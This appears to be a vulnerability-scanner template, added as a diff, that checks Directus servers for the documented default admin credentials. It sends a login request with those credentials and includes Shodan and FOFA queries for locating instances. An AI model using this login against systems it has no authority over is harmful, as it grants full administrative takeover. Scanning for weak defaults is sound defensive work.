@@ -1,0 +1,51 @@
+id: directus-default-login
+
+info:
+  name: Directus - Default Login
+  author: pdneo
+  severity: high
+  description: |
+    Directus accepts the administrator credentials admin@example.com / d1r3ctu5 from the Docker Compose example in its documentation, which many deployments copied unchanged. The administrator controls every collection, user, role, file and Flow on the instance.
+  reference:
+    - https://github.com/directus/directus/discussions/17005
+    - https://community.directus.com/t/fresh-install-login-credentials-portainer-docker-setup/1007
+    - https://directus.com/docs/self-hosting/deploying
+    - https://github.com/directus/directus/blob/main/api/src/utils/create-admin.ts
+  classification:
+    cpe: cpe:2.3:a:monospace:directus:*:*:*:*:-:*:*:*
+  metadata:
+    max-request: 1
+    vendor: monospace
+    product: directus
+    shodan-query: http.title:"Directus"
+    fofa-query: title="Directus"
+    google-query: 'X-Powered-By: Directus'
+  tags: directus,default-login
+
+variables:
+  username: admin@example.com
+  password: d1r3ctu5
+
+http:
+  - raw:
+      - |
+        POST /auth/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        Accept: application/json
+
+        {"email":"{{username}}","password":"{{password}}"}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains(content_type, "application/json")'
+          - 'regex("\"access_token\"\\s*:\\s*\"eyJ[A-Za-z0-9_-]+\\.[A-Za-z0-9_-]+\\.[A-Za-z0-9_-]+\"", body)'
+          - 'contains_all(body, "\"refresh_token\"", "\"expires\"")'
+        condition: and
+
+    extractors:
+      - type: dsl
+        dsl:
+          - username + ":" + password
